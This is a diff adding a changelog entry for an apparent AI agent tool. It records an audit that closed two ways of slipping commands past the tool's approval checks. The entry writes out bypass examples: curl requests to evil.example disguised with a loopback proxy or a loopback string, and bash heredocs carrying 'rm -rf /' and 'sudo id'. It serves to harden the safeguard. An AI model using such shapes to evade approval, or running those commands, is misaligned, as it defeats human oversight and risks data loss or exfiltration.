@@ -1,5 +1,24 @@
 # Changelog
 
+## 0.13.2 (2026-12-31)
+
+Independent audit of the v0.13.1 approval relaxations (which the human explicitly requested in the QQ chat at
+02:14 CST) found two ways the exemptions could be gamed; both are tightened without losing the intended convenience.
+
+- `core/security.py` — loopback-egress exemption: now requires **every** target host of the segment to be a loopback
+  literal (`127/8`, `localhost`, `::1`), parsed from URLs (or bare `host[:port]` arguments), and rejects the segment
+  whenever a proxy flag (`-x`, `-xURL`, `--proxy`) is present. Previously any segment merely containing a loopback
+  string was exempt, so `curl -x http://127.0.0.1:3128 http://evil.example/x`,
+  `curl http://evil.example/?u=127.0.0.1` and `curl -d 127.0.0.1 http://evil.example/x` ran without approval.
+- `core/security.py` — `strip_heredoc_bodies()`: a quoted heredoc fed to a shell interpreter (`bash`, `sh`, `zsh`,
+  `dash`, `ksh`, `fish`, `csh`, `tcsh`, `busybox`, including `| bash`) is executable code, so its body stays in the
+  scanned text; only data-consuming interpreters (python, cat, …) keep the exemption. Previously
+  `bash <<'EOF'\nrm -rf /\nEOF` / `sh <<'EOF'\nsudo id\nEOF` were allowed outright.
+- Kept: read-only `systemctl` probes, loopback HTTP, quoted-heredoc data bodies (e.g. `python3 - <<'EOF'`),
+  in-workspace `rm -r`, per-segment classification.
+- Tests: `tests/test_security.py::test_system_mode_exemptions_cannot_be_gamed` (7 still-ask egress shapes, 4
+  shell-heredoc shapes, exemption controls). 303 passed, ruff clean.
+
 ## 0.13.1 (2026-12-31)
 
 Turn budget default up to 150, and far fewer approval prompts: read-only forms of a
